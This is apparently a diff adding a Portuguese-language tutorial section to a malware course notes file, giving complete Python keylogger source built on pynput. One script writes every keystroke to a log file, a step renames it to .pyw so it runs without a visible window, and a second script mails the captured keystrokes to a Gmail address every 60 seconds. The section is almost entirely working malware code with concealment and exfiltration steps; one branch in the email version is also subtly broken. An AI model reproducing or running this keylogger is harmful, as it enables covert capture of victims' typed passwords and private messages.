@@ -146,3 +146,123 @@ MALWARE
   python .\desciptografar.py
 
   
+#KeyLogger
+
+ #Instalar o pyinput
+   pip install pyinput
+
+#Criar hierarquia de pastas
+
+KEYLOGGER
+    *keylogger.py
+
+*keylogger.py (Código para capturar as teclas digitadas)  
+  from pynput import keyboard 
+
+  IGNORAR = {
+      keyboard.Key.shift,
+      keyboard.Key.shift_r,
+      keyboard.Key.ctrl_l,
+      keyboard.Key.ctrl_r,
+      keyboard.Key.alt_l,
+      keyboard.Key.alt_r,
+      keyboard.Key.caps_lock,
+      keyboard.Key.cmd
+  }
+  
+  def on_press(key):
+      try: 
+          # se for uma tecla "normal" (letra, número, símboolo)
+          with open("log.txt", "a", encoding="utf-8") as f:
+              f.write(key.char)
+  
+      except AttributeError:
+          with open("log.txt", "a", encoding="utf-8") as f:
+              if key == keyboard.Key.space:
+                  f.write(" ")
+              elif key == keyboard.Key.enter:
+                  f.write("\n")
+              elif key == keyboard.Key.tab:
+                  f.write("\t")
+              elif key == keyboard.Key.backspace:
+                  f.write(" ")
+              elif key == keyboard.Key.esc:
+                  f.write(" [ESC] ")
+              elif key in IGNORAR:
+                  pass 
+              else:
+                  f.write(f"[{key}] ")
+  
+  with keyboard.Listener(on_press=on_press) as listener:
+      listener.join()
+
+#Rodar arquivo keylogger.py no terminal(Iniciando o arquivo de captação de teclas)
+  python .\keylogger.py
+
+#Deixando o o Keylogger inivível(Renomear o arquivo de keylogger.py para keylogger.pyw)
+  ren .\keylogger.py .\keylogger.pyw
+
+#Criando arquivo para enviar os dados para email (Envia os logs por email)
+
+KEYLOGGER
+    *keylogger.py
+    *keylogger_email.py
+
+#Código do arquivo keylogger_email.py
+
+  from pynput import keyboard 
+  import smtplib
+  from email.mime.text import MIMEText
+  from threading import Timer 
+  
+  log = ""
+  
+  #CONFIGURAÇÕES DE E-MAIL 
+  EMAIL_ORIGEM = "seu_email"
+  EMAIL_DESTINO= "seu_email"
+  SENHA_EMAIL = "senha gerada pelo google pass"
+  
+  def enviar_email():
+      global log 
+      if log:
+          msg = MIMEText(log)
+          msg['SUBJECT'] = "Dados capturados pelo keylogger"
+          msg['From'] = EMAIL_ORIGEM
+          msg['To']= EMAIL_DESTINO 
+          
+          try:
+              server = smtplib.SMTP("smtp.gmail.com", 587)
+              server.starttls()
+              server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+              server.send_message(msg)
+              server.quit()
+          except Exception as e:
+              print("Erro ao enviar", e)
+      
+          log = ""
+  
+      # Agendar o envio a cada 60 segundos
+      Timer(60, enviar_email).start()
+  
+  def on_press(key):
+      global log
+      try:
+          log+= key.char 
+      except AttributeError:
+          if key == keyboard.Key.space:
+              log +=" "
+          elif key == keyboard.Key.enter:
+              log += "\n"
+          elif keyboard.Key.backspace:
+              log+="[<]"
+          else:
+              pass # Ignorar control, shift, etc...
+  
+  # Inicia o keylogger e o envio automático
+  with keyboard.Listener(on_press=on_press) as listener:
+      enviar_email()
+      listener.join()
+
+#Iniciar arquivo keylogger_email.py
+  python .\keylogger_email.py
+      
